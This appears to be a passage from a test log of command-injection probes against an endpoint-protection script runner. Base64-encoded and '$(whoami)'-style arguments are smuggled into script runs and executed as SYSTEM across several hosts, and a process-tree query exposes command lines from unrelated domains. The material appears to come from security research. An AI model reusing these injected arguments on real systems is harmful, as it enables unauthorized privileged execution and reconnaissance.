QBuAGMAZQBkACAAVABoAHIAZQBhAHQAIABQAHIAbwB0AGUAYwB0AGkAbwBuACcACgApAAoAZgBvAHIAZQBhAGMAaAAgACgAJABkAGkAcgAgAGkAbgAgACQAdwByAGEAcABwAGUAcgBEAGkAcgBzACkAIAB7AAoAIAAgACAAIAAkAHMAYwByAGkAcAB0AHMAIAA9ACAARwBlAHQALQBDAGgAaQBsAGQASQB0AGUAbQAgACIAJABkAGkAcgBcACoALgBwAHMAMQAiACAALQBFAHIAcgBvAHIAQQBjAHQAaQBvAG4AIABTAGkAbABlAG4AdABsAHkAQwBvAG4AdABpAG4AdQBlAAoAIAAgACAAIABmAG8AcgBlAGEAYwBoACAAKAAkAHMAIABpAG4AIAAkAHMAYwByAGkAcAB0AHMAKQAgAHsACgAgACAAIAAgACAAIAAgACAAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAiAFcAUgBBAFAAUABFAFIAXwBTAEMAUgBJAFAAVAA6ACAAJAAoACQAcwAuAEYAdQBsAGwATgBhAG0AZQApACAAUwBJAFoARQA9ACQAKAAkAHMALgBMAGUAbgBnAHQAaAApACIACgAgACAAIAAgACAAIAAgACAAJABmAGkAcgBzAHQANQAgAD0AIABHAGUAdAAtAEMAbwBuAHQAZQBuAHQAIAAkAHMALgBGAHUAbABsAE4AYQBtAGUAIAAtAEYAaQByAHMAdAAgADUAIAAtAEUAcgByAG8AcgBBAGMAdABpAG8AbgAgAFMAaQBsAGUAbgB0AGwAeQBDAG8AbgB0AGkAbgB1AGUACgAgACAAIAAgACAAIAAgACAAZgBvAHIAZQBhAGMAaAAgACgAJABsAGkAbgBlACAAaQBuACAAJABmAGkAcgBzAHQANQApACAAewAgAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAIgAgACAAfAAgACQAbABpAG4AZQAiACAAfQAKACAAIAAgACAAfQAKAH0ACgAKACMAIABUAHIAYQBuAHMAYwByAGkAcAB0ACAAaQBuAGYAbwAKACQAdAByAGEAbgBzAGMAcgBpAHAAdABzACAAPQAgAEcAZQB0AC0AQwBoAGkAbABkAEkAdABlAG0AIAAnAEMAOgBcAFAAcgBvAGcAcgBhAG0ARABhAHQAYQBcAE0AaQBjAHIAbwBzAG8AZgB0AFwAVwBpAG4AZABvAHcAcwAgAEQAZQBmAGUAbgBkAGUAcgAgAEEAZAB2AGEAbgBjAGUAZAAgAFQAaAByAGUAYQB0ACAAUAByAG8AdABlAGMAdABpAG8AbgBcAFQAZQBtAHAAXABQAFMAUwBjAHIAaQBwAHQATwB1AHQAcAB1AHQAcwBcAFAAUwBTAGMAcgBpAHAAdABfAFQAcgBhAG4AcwBjAHIAaQBwAHQAXwAqACcAIAAtAEUAcgByAG8AcgBBAGMAdABpAG8AbgAgAFMAaQBsAGUAbgB0AGwAeQBDAG8AbgB0AGkAbgB1AGUAIAB8ACAAUwBvAHIAdAAtAE8AYgBqAGUAYwB0ACAATABhAHMAdABXAHIAaQB0AGUAVABpAG0AZQAgAC0ARABlAHMAYwBlAG4AZABpAG4AZwAgAHwAIABTAGUAbABlAGMAdAAtAE8AYgBqAGUAYwB0ACAALQBGAGkAcgBzAHQAIAAzAAoAZgBvAHIAZQBhAGMAaAAgACgAJAB0ACAAaQBuACAAJAB0AHIAYQBuAHMAYwByAGkAcAB0AHMAKQAgAHsACgAgACAAIAAgAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAIgBgAG4AVABSAEEATgBTAEMAUgBJAFAAVAA6ACAAJAAoACQAdAAuAE4AYQBtAGUAKQAgAFMASQBaAEUAPQAkACgAJAB0AC4ATABlAG4AZwB0AGgAKQAiAAoAIAAgACAAIAAkAGgAZQBhAGQAZQByACAAPQAgAEcAZQB0AC0AQwBvAG4AdABlAG4AdAAgACQAdAAuAEYAdQBsAGwATgBhAG0AZQAgAC0ARgBpAHIAcwB0ACAAMQA1AAoAIAAgACAAIABmAG8AcgBlAGEAYwBoACAAKAAkAGwAaQBuAGUAIABpAG4AIAAkAGgAZQBhAGQAZQByACkAIAB7ACAAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAiACAAIAAkAGwAaQBuAGUAIgAgAH0ACgB9AAoACgAjACAATQBvAGQAdQBsAGUAIABwAGEAdABoACAAYQBuAGQAIABsAG8AYQBkAGUAZAAgAGEAcwBzAGUAbQBiAGwAaQBlAHMACgBXAHIAaQB0AGUALQBPAHUAdABwAHUAdAAgACIAYABuAE0ATwBEAFUATABFAF8AUABBAFQASAA6ACAAJABlAG4AdgA6AFAAUwBNAG8AZAB1AGwAZQBQAGEAdABoACIACgBXAHIAaQB0AGUALQBPAHUAdABwAHUAdAAgACIATABPAEEARABFAEQAXwBBAFMAUwBFAE0AQgBMAEkARQBTADoAIAAkACgAWwBBAHAAcABEAG8AbQBhAGkAbgBdADoAOgBDAHUAcgByAGUAbgB0AEQAbwBtAGEAaQBuAC4ARwBlAHQAQQBzAHMAZQBtAGIAbABpAGUAcwAoACkALgBDAG8AdQBuAHQAKQAiAA==}"
+EXEC_POLICY: Bypass
+LANGUAGE: FullLanguage
+PSVERSIONTABLE: 5.1.19041.6456
+
+TRANSCRIPT: PSScript_Transcript_{CF5262FE-A13C-4A42-9900-19106A462881}.txt SIZE=10675
+  **********************
+  Windows PowerShell transcript start
+  Start time: 20260305025001
+  Username: BALLPIT\SYSTEM
+  RunAs User: BALLPIT\SYSTEM
+  Configuration Name: 
+  Machine: WS2 (Microsoft Windows NT 10.0.19045.0)
+  Host Application: C:\Windows\system32\WindowsPowerShell\v1.0\powershell.exe -ExecutionPolicy Bypass -NoProfile -NonInteractive -Command & {if ($ExecutionContext.SessionState.LanguageMode -eq 'FullLanguage') {$OutputEncoding = [Console]::OutputEncoding =[System.Text.Encoding]::UTF8}else {chcp 65001};Start-Transcript -Path 'C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{CF5262FE-A13C-4A42-9900-19106A462881}.txt'; &  'C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Downloads\PSScript_{CF5262FE-A13C-4A42-9900-19106A462881}.ps1' VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAiAD0APQA9ACAAVwBSAEEAUABQAEUAUgBfAEQARQBFAFAAXwBBAE4AQQBMAFkAUwBJAFMAIAA9AD0APQAiAAoAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAiAFAASQBEADoAIAAkAFAASQBEACIACgBXAHIAaQB0AGUALQBPAHUAdABwAHUAdAAgACIAUABBAFIARQBOAFQAOgAgACQAKAAoAEcAZQB0AC0AUAByAG8AYwBlAHMAcwAgAC0ASQBkACAAJABQAEkARAApAC4AUABhAHIAZQBuAHQALgBJAGQAKQAgACgAJAAoACgARwBlAHQALQBQAHIAbwBjAGUAcwBzACAALQBJAGQAIAAkAFAASQBEACkALgBQAGEAcgBlAG4AdAAuAFAAcgBvAGMAZQBzAHMATgBhAG0AZQApACkAIgAKAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAIgBDAE0ARABMAEkATgBFADoAIAAkACgAWwBFAG4AdgBpAHIAbwBuAG0AZQBuAHQAXQA6ADoAQwBvAG0AbQBhAG4AZABMAGkAbgBlACkAIgAKAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAIgBFAFgARQBDAF8AUABPAEwASQBDAFkAOgAgACQAKABHAGUAdAAtAEUAeABlAGMAdQB0AGkAbwBuAFAAbwBsAGkAYwB5ACkAIgAKAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAIgBMAEEATgBHAFUAQQBHAEUAOgAgACQAKAAkAEUAeABlAGMAdQB0AGkAbwBuAEMAbwBuAHQAZQB4AHQALgBTAGUAcwBzAGkAbwBuAFMAdABhAHQAZQAuAEwAYQBuAGcAdQBhAGcAZQBNAG8AZABlACkAIgAKAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAIgBQAFMAVgBFAFIAUwBJAE8ATgBUAEEAQgBMAEUAOgAgACQAKAAkAFAAUwBWAGUAcgBzAGkAbwBuAFQAYQBiAGwAZQAuAFAAUwBWAGUAcgBzAGkAbwBuACkAIgAKAAoAIwAgAEMAaABlAGMAawAgAGYAbwByACAAUwBlAG4AcwBlAEkAUgAgAHcAcgBhAHAAcABlAHIAIABmAGkAbABlAHMACgAkAHcAcgBhAHAAcABlAHIARABpAHIAcwAgAD0AIABAACgACgAgACAAIAAgACcAQwA6AFwAUAByAG8AZwByAGEAbQBEAGEAdABhAFwATQBpAGMAcgBvAHMAbwBmAHQAXABXAGkAbgBkAG8AdwBzACAARABlAGYAZQBuAGQAZQByACAAQQBkAHYAYQBuAGMAZQBkACAAVABoAHIAZQBhAHQAIABQAHIAbwB0AGUAYwB0AGkAbwBuAFwAVABlAG0AcAAnACwACgAgACAAIAAgACcAQwA6AFwAUAByAG8AZwByAGEAbQBEAGEAdABhAFwATQBpAGMAcgBvAHMAbwBmAHQAXABXAGkAbgBkAG8AdwBzACAARABlAGYAZQBuAGQAZQByACAAQQBkAHYAYQBuAGMAZQBkACAAVABoAHIAZQBhAHQAIABQAHIAbwB0AGUAYwB0AGkAbwBuACcACgApAAoAZgBvAHIAZQBhAGMAaAAgACgAJABkAGkAcgAgAGkAbgAgACQAdwByAGEAcABwAGUAcgBEAGkAcgBzACkAIAB7AAoAIAAgACAAIAAkAHMAYwByAGkAcAB0AHMAIAA9ACAARwBlAHQALQBDAGgAaQBsAGQASQB0AGUAbQAgACIAJABkAGkAcgBcACoALgBwAHMAMQAiACAALQBFAHIAcgBvAHIAQQBjAHQAaQBvAG4AIABTAGkAbABlAG4AdABsAHkAQwBvAG4AdABpAG4AdQBlAAoAIAAgACAAIABmAG8AcgBlAGEAYwBoACAAKAAkAHMAIABpAG4AIAAkAHMAYwByAGkAcAB0AHMAKQAgAHsACgAgACAAIAAgACAAIAAgACAAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAiAFcAUgBBAFAAUABFAFIAXwBTAEMAUgBJAFAAVAA6ACAAJAAoACQAcwAuAEYAdQBsAGwATgBhAG0AZQApACAAUwBJAFoARQA9ACQAKAAkAHMALgBMAGUAbgBnAHQAaAApACIACgAgACAAIAAgACAAIAAgACAAJABmAGkAcgBzAHQANQAgAD0AIABHAGUAdAAtAEMAbwBuAHQAZQBuAHQAIAAkAHMALgBGAHUAbABsAE4AYQBtAGUAIAAtAEYAaQByAHMAdAAgADUAIAAtAEUAcgByAG8AcgBBAGMAdABpAG8AbgAgAFMAaQBsAGUAbgB0AGwAeQBDAG8AbgB0AGkAbgB1AGUACgAgACAAIAAgACAAIAAgACAAZgBvAHIAZQBhAGMAaAAgACgAJABsAGkAbgBlACAAaQBuACAAJABmAGkAcgBzAHQANQApACAAewAgAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAIgAgACAAfAAgACQAbABpAG4AZQAiACAAfQAKACAAIAAgACAAfQAKAH0ACgAKACMAIABUAHIAYQBuAHMAYwByAGkAcAB0ACAAaQBuAGYAbwAKACQAdAByAGEAbgBzAGMAcgBpAHAAdABzACAAPQAgAEcAZQB0AC0AQwBoAGkAbABkAEkAdABlAG0AIAAnAEMAOgBcAFAAcgBvAGcAcgBhAG0ARABhAHQAYQBcAE0AaQBjAHIAbwBzAG8AZgB0AFwAVwBpAG4AZABvAHcAcwAgAEQAZQBmAGUAbgBkAGUAcgAgAEEAZAB2AGEAbgBjAGUAZAAgAFQAaAByAGUAYQB0ACAAUAByAG8AdABlAGMAdABpAG8AbgBcAFQAZQBtAHAAXABQAFMAUwBjAHIAaQBwAHQATwB1AHQAcAB1AHQAcwBcAFAAUwBTAGMAcgBpAHAAdABfAFQAcgBhAG4AcwBjAHIAaQBwAHQAXwAqACcAIAAtAEUAcgByAG8AcgBBAGMAdABpAG8AbgAgAFMAaQBsAGUAbgB0AGwAeQBDAG8AbgB0AGkAbgB1AGUAIAB8ACAAUwBvAHIAdAAtAE8AYgBqAGUAYwB0ACAATABhAHMAdABXAHIAaQB0AGUAVABpAG0AZQAgAC0ARABlAHMAYwBlAG4AZABpAG4AZwAgAHwAIABTAGUAbABlAGMAdAAtAE8AYgBqAGUAYwB0ACAALQBGAGkAcgBzAHQAIAAzAAoAZgBvAHIAZQBhAGMAaAAgACgAJAB0ACAAaQBuACAAJAB0AHIAYQBuAHMAYwByAGkAcAB0AHMAKQAgAHsACgAgACAAIAAgAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAIgBgAG4AVABSAEEATgBTAEMAUgBJAFAAVAA6ACAAJAAoACQAdAAuAE4AYQBtAGUAKQAgAFMASQBaAEUAPQAkACgAJAB0AC4ATABlAG4AZwB0AGgAKQAiAAoAIAAgACAAIAAkAGgAZQBhAGQAZQByACAAPQAgAEcAZQB0AC0AQwBvAG4AdABlAG4AdAAgACQAdAAuAEYAdQBsAGwATgBhAG0AZQAgAC0ARgBpAHIAcwB0ACAAMQA1AAoAIAAgACAAIABmAG8AcgBlAGEAYwBoACAAKAAkAGwAaQBuAGUAIABpAG4AIAAkAGgAZQBhAGQAZQByACkAIAB7ACAAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAiACAAIAAkAGwAaQBuAGUAIgAgAH0ACgB9AAoACgAjACAATQBvAGQAdQBsAGUAIABwAGEAdABoACAAYQBuAGQAIABsAG8AYQBkAGUAZAAgAGEAcwBzAGUAbQBiAGwAaQBlAHMACgBXAHIAaQB0AGUALQBPAHUAdABwAHUAdAAgACIAYABuAE0ATwBEAFUATABFAF8AUABBAFQASAA6ACAAJABlAG4AdgA6AFAAUwBNAG8AZAB1AGwAZQBQAGEAdABoACIACgBXAHIAaQB0AGUALQBPAHUAdABwAHUAdAAgACIATABPAEEARABFAEQAXwBBAFMAUwBFAE0AQgBMAEkARQBTADoAIAAkACgAWwBBAHAAcABEAG8AbQBhAGkAbgBdADoAOgBDAHUAcgByAGUAbgB0AEQAbwBtAGEAaQBuAC4ARwBlAHQAQQBzAHMAZQBtAGIAbABpAGUAcwAoACkALgBDAG8AdQBuAHQAKQAiAA==}
+  Process ID: 5876
+  PSVersion: 5.1.19041.6456
+  PSEdition: Desktop
+  PSCompatibleVersions: 1.0, 2.0, 3.0, 4.0, 5.0, 5.1.19041.6456
+  BuildVersion: 10.0.19041.6456
+  CLRVersion: 4.0.30319.42000
+  WSManStackVersion: 3.0
+
+TRANSCRIPT: PSScript_Transcript_{6E2FF3D3-1BDB-48C5-AB1F-8988DB63AC26}.txt SIZE=1424
+  **********************
+  Windows PowerShell transcript start
+  Start time: 20260305023924
+  Username: BALLPIT\SYSTEM
+  RunAs User: BALLPIT\SYSTEM
+  Configuration Name: 
+  Machine: WS2 (Microsoft Windows NT 10.0.19045.0)
+  Host Application: C:\Windows\system32\WindowsPowerShell\v1.0\powershell.exe -ExecutionPolicy Bypass -NoProfile -NonInteractive -Command & {if ($ExecutionContext.SessionState.LanguageMode -eq 'FullLanguage') {$OutputEncoding = [Console]::OutputEncoding =[System.Text.Encoding]::UTF8}else {chcp 65001};Start-Transcript -Path 'C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{6E2FF3D3-1BDB-48C5-AB1F-8988DB63AC26}.txt'; &  'C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Downloads\PSScript_{6E2FF3D3-1BDB-48C5-AB1F-8988DB63AC26}.ps1' Write-Output RANDOM_EXEC:$(whoami) SCRIPT=$($MyInvocation.ScriptName) ARGS=$args}
+  Process ID: 6528
+  PSVersion: 5.1.19041.6456
+  PSEdition: Desktop
+  PSCompatibleVersions: 1.0, 2.0, 3.0, 4.0, 5.0, 5.1.19041.6456
+  BuildVersion: 10.0.19041.6456
+  CLRVersion: 4.0.30319.42000
+  WSManStackVersion: 3.0
+
+TRANSCRIPT: PSScript_Transcript_{0D077AC5-9571-4C31-99CC-5B6031436319}.txt SIZE=1404
+  **********************
+  Windows PowerShell transcript start
+  Start time: 20260305023631
+  Username: BALLPIT\SYSTEM
+  RunAs User: BALLPIT\SYSTEM
+  Configuration Name: 
+  Machine: WS2 (Microsoft Windows NT 10.0.19045.0)
+  Host Application: C:\Windows\system32\WindowsPowerShell\v1.0\powershell.exe -ExecutionPolicy Bypass -NoProfile -NonInteractive -Command & {if ($ExecutionContext.SessionState.LanguageMode -eq 'FullLanguage') {$OutputEncoding = [Console]::OutputEncoding =[System.Text.Encoding]::UTF8}else {chcp 65001};Start-Transcript -Path 'C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{0D077AC5-9571-4C31-99CC-5B6031436319}.txt'; &  'C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Downloads\PSScript_{0D077AC5-9571-4C31-99CC-5B6031436319}.ps1' Write-Output RANDOM_EXEC:$(whoami) SCRIPT=$($MyInvocation.ScriptName) ARGS=$args}
+  Process ID: 5576
+  PSVersion: 5.1.19041.6456
+  PSEdition: Desktop
+  PSCompatibleVersions: 1.0, 2.0, 3.0, 4.0, 5.0, 5.1.19041.6456
+  BuildVersion: 10.0.19041.6456
+  CLRVersion: 4.0.30319.42000
+  WSManStackVersion: 3.0
+
+MODULE_PATH: C:\Program Files\WindowsPowerShell\Modules;C:\Windows\system32\WindowsPowerShell\v1.0\Modules
+LOADED_ASSEMBLIES: 21
+
+
+--- P7_B_COMMENT_INJECT ---
+Status: Succeeded
+Time: 17:50:42
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{A606E60C-4E2E-4423-94BF-B5B8262F6D9A}.txt
+
+
+--- P7_C_B64_COMMENT ---
+Status: Succeeded
+Time: 17:51:15
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{73232378-59C9-4A59-B55D-4E2190555F66}.txt
+
+
+--- P8_A_WS4_ARGS ---
+Status: Succeeded
+Time: 17:52:41
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{2AFEE131-3CC8-49C3-910D-6D32656D6E62}.txt
+ARGS:
+nt authority\system
+ws4
+
+
+--- P8_B_FS1_ARGS ---
+Status: TIMEOUT
+Time: 17:56:05
+Output:
+GET_OUTPUT_FAIL: The remote server returned an error: (400) Bad Request.
+
+--- P8_C_WS4_METHODS ---
+Status: Succeeded
+Time: 17:56:54
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{12F24BC9-96F2-4BFC-92A1-A88C6D71453C}.txt
+=== WS4_METHOD_MATRIX ===
+M1=nt authority\system
+M2=ws4
+M3=M3_OK
+M4=M4_WS4
+M5=M5_OK
+M6=M6_OK
+M13=ERR
+WS4_METHODS=7
+
+
+--- P8_D_FS1_METHODS ---
+Status: Succeeded
+Time: 17:57:27
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{8AEE19D4-4779-471B-98B9-9CBD085D7135}.txt
+=== FS1_METHOD_MATRIX ===
+M1=nt authority\system
+M2=fs1
+M3=M3_OK
+M4=M4_FS1
+M5=M5_OK
+DOMAIN=BALLPIT
+DNSDOMAIN=ballpit.int
+FS1_METHODS=7
+
+
+--- P9_A_PROCESS_TREE ---
+Status: Succeeded
+Time: 17:57:42
+Output:
+Rows=20
+  {"DeviceName":"blackhat","FileName":"powershell.exe","ProcessCommandLine":"powershell.exe -ExecutionPolicy Bypass -NoProfile -NonInteractive -Command \"\u0026 {if ($ExecutionContext.SessionState.LanguageMode -eq \u0027FullLanguage\u0027) {$OutputEncoding = [Console]::OutputEncoding =[System.Text.Encoding]::UTF8}else {chcp 65001};Start-Transcript -Path \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\Temp\\PSScriptOutputs\\PSScript_Transcript_{B8FE55A9-DDB4-42E4-826A-BBBAD1029788}.txt\u0027; \u0026  \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\Downloads\\PSScript_{B8FE55A9-DDB4-42E4-826A-BBBAD1029788}.ps1\u0027 }\"","count_":1}
+  {"DeviceName":"gh-det11-hz.ghlabhz.internal","FileName":"powershell.exe","ProcessCommandLine":"powershell.exe -ExecutionPolicy AllSigned -NoProfile -NonInteractive -Command \"\u0026 {$OutputEncoding = [Console]::OutputEncoding =[System.Text.Encoding]::UTF8;$scriptFileStream = [System.IO.File]::Open(\u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\DataCollection\\8769.14770012.0.14770012-ad599f159b160b4c1aca3de2229d303331863d16\\aceb19ff-8484-4db4-b8f6-f5a8d03a8c4a.ps1\u0027, [System.IO.FileMode]::Open, [System.IO.FileAccess]::Read, [System.IO.FileShare]::Read);$calculatedHash = Get-FileHash \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\DataCollection\\8769.14770012.0.14770012-ad599f159b160b4c1aca3de2229d303331863d16\\aceb19ff-8484-4db4-b8f6-f5a8d03a8c4a.ps1\u0027 -Algorithm SHA256;if (!($calculatedHash.Hash -eq \u0027dbbfb140f9361285ac5bd21977210f6b9228bcba4769929854c66fb2b2e0b1ed\u0027)) { exit 323;}; . \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\DataCollection\\8769.14770012.0.14770012-ad599f159b160b4c1aca3de2229d303331863d16\\aceb19ff-8484-4db4-b8f6-f5a8d03a8c4a.ps1\u0027 }\"","count_":1}
+  {"DeviceName":"gh-det11-hz.ghlabhz.internal","FileName":"powershell.exe","ProcessCommandLine":"powershell.exe -ExecutionPolicy AllSigned -NoProfile -NonInteractive -Command \"\u0026 {$OutputEncoding = [Console]::OutputEncoding =[System.Text.Encoding]::UTF8;$scriptFileStream = [System.IO.File]::Open(\u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\DataCollection\\8769.14770012.0.14770012-ad599f159b160b4c1aca3de2229d303331863d16\\3fa4876e-3ae5-4c59-9a4d-08a7400268a5.ps1\u0027, [System.IO.FileMode]::Open, [System.IO.FileAccess]::Read, [System.IO.FileShare]::Read);$calculatedHash = Get-FileHash \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\DataCollection\\8769.14770012.0.14770012-ad599f159b160b4c1aca3de2229d303331863d16\\3fa4876e-3ae5-4c59-9a4d-08a7400268a5.ps1\u0027 -Algorithm SHA256;if (!($calculatedHash.Hash -eq \u0027e241d6caf9cde934c0e56a4ae206d170838405d8d54fbdea17a9881d4f60e5a1\u0027)) { exit 323;}; . \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\DataCollection\\8769.14770012.0.14770012-ad599f159b160b4c1aca3de2229d303331863d16\\3fa4876e-3ae5-4c59-9a4d-08a7400268a5.ps1\u0027 }\"","count_":1}
+  {"DeviceName":"dc01.hatchery.local","FileName":"powershell.exe","ProcessCommandLine":"powershell.exe -ExecutionPolicy AllSigned -NoProfile -NonInteractive -Command \"\u0026 {$OutputEncoding = [Console]::OutputEncoding =[System.Text.Encoding]::UTF8;$scriptFileStream = [System.IO.File]::Open(\u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\DataCollection\\8824.14770012.0.14770012-49d5d8656f67e12e259da53d1c3d340b6bf96b2d\\71e89914-243c-42d2-8567-6e52454f6954.ps1\u0027, [System.IO.FileMode]::Open, [System.IO.FileAccess]::Read, [System.IO.FileShare]::Read);$calculatedHash = Microsoft.PowerShell.Utility\\Get-FileHash \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\DataCollection\\8824.14770012.0.14770012-49d5d8656f67e12e259da53d1c3d340b6bf96b2d\\71e89914-243c-42d2-8567-6e52454f6954.ps1\u0027 -Algorithm SHA256;if (!($calculatedHash.Hash -eq \u0027e33617c0e01a0c711b4eba60325623d1b4c347612e2c17ffe20cff93cdc794e3\u0027)) { exit 323;}; . \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\DataCollection\\8824.14770012.0.14770012-49d5d8656f67e12e259da53d1c3d340b6bf96b2d\\71e89914-243c-42d2-8567-6e52454f6954.ps1\u0027 }\"","count_":1}
+  {"DeviceName":"dc01.hatchery.local","FileName":"powershell.exe","ProcessCommandLine":"powershell.exe -ExecutionPolicy AllSigned -NoProfile -NonInteractive -Command \"\u0026 {$OutputEncoding = [Console]::OutputEncoding =[System.Text.Encoding]::UTF8;$scriptFileStream = [System.IO.File]::Open(\u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\DataCollection\\8824.14770012.0.14770012-49d5d8656f67e12e259da53d1c3d340b6bf96b2d\\93514365-7ff3-4f5e-9dfd-7eb9f6b779a7.ps1\u0027, [System.IO.FileMode]::Open, [System.IO.FileAccess]::Read, [System.IO.FileShare]::Read);$calculatedHash = Microsoft.PowerShell.Utility\\Get-FileHash \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\DataCollection\\8824.14770012.0.14770012-49d5d8656f67e12e259da53d1c3d340b6bf96b2d\\93514365-7ff3-4f5e-9dfd-7eb9f6b779a7.ps1\u0027 -Algorithm SHA256;if (!($calculatedHash.Hash -eq \u0027e0c7c6d4d5dbc16c28bcc0e836d45c3533a457ea343b0f6e2e66e659657052c8\u0027)) { exit 323;}; . \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\DataCollection\\8824.14770012.0.14770012-49d5d8656f67e12e259da53d1c3d340b6bf96b2d\\93514365-7ff3-4f5e-9dfd-7eb9f6b779a7.ps1\u0027 }\"","count_":1}
+  {"DeviceName":"ws2.ballpit.int","FileName":"powershell.exe","ProcessCommandLine":"powershell.exe -ExecutionPolicy AllSigned -NoProfile -NonInteractive -Command \"\u0026 {if ($ExecutionContext.SessionState.LanguageMode -eq \u0027FullLanguage\u0027) {$OutputEncoding = [Console]::OutputEncoding =[System.Text.Encoding]::UTF8}else {chcp 65001}; \u0026  \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\DataCollection\\8824.14770012.0.14770012-dec5ebcf8f5aaa54009b8d052dc6b4b7b48cb0fd\\93514365-7ff3-4f5e-9dfd-7eb9f6b779a7.ps1\u0027 }\"","count_":1}
+  {"DeviceName":"blackhat","FileName":"powershell.exe","ProcessCommandLine":"powershell.exe -ExecutionPolicy Bypass -NoProfile -NonInteractive -Command \"\u0026 {if ($ExecutionContext.SessionState.LanguageMode -eq \u0027FullLanguage\u0027) {$OutputEncoding = [Console]::OutputEncoding =[System.Text.Encoding]::UTF8}else {chcp 65001};Start-Transcript -Path \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\Temp\\PSScriptOutputs\\PSScript_Transcript_{EC6C8961-C331-4AD2-AE1D-7D7FE449C0BB}.txt\u0027; \u0026  \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\Downloads\\PSScript_{EC6C8961-C331-4AD2-AE1D-7D7FE449C0BB}.ps1\u0027 }\"","count_":1}
+  {"DeviceName":"ws2.ballpit.int","FileName":"powershell.exe","ProcessCommandLine":"powershell.exe -ExecutionPolicy Bypass -NoProfile -NonInteractive -Command \"\u0026 {if ($ExecutionContext.SessionState.LanguageMode -eq \u0027FullLanguage\u0027) {$OutputEncoding = [Console]::OutputEncoding =[System.Text.Encoding]::UTF8}else {chcp 65001};Start-Transcript -Path \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\Temp\\PSScriptOutputs\\PSScript_Transcript_{07DA8539-550D-4320-BBE1-7F1C9D081FE1}.txt\u0027; \u0026  \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\Downloads\\PSScript_{07DA8539-550D-4320-BBE1-7F1C9D081FE1}.ps1\u0027 VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAiAFAAWQBfAEUAWABFAEMAOgAkACgAdwBoAG8AYQBtAGkAKQAgACQAKABoAG8AcwB0AG4AYQBtAGUAKQAgAEUAWABUAD0ALgBwAHkAIABMAEEATgBHAD0AJAAoACQARQB4AGUAYwB1AHQAaQBvAG4AQwBvAG4AdABlAHgAdAAuAFMAZQBzAHMAaQBvAG4AUwB0AGEAdABlAC4ATABhAG4AZwB1AGEAZwBlAE0AbwBkAGUAKQAiAA==}\"","count_":1}
+  {"DeviceName":"ws2.ballpit.int","FileName":"powershell.exe","ProcessCommandLine":"powershell.exe -ExecutionPolicy Bypass -NoProfile -NonInteractive -Command \"\u0026 {if ($ExecutionContext.SessionState.LanguageMode -eq \u0027FullLanguage\u0027) {$OutputEncoding = [Console]::OutputEncoding =[System.Text.Encoding]::UTF8}else {chcp 65001};Start-Transcript -Path \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\Temp\\PSScriptOutputs\\PSScript_Transcript_{8D5D47BD-4B9F-4F60-BB59-F37687057675}.txt\u0027; \u0026  \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\Downloads\\PSScript_{8D5D47BD-4B9F-4F60-BB59-F37687057675}.ps1\u0027 TXT_HOST_$(hostname)}\"","count_":1}
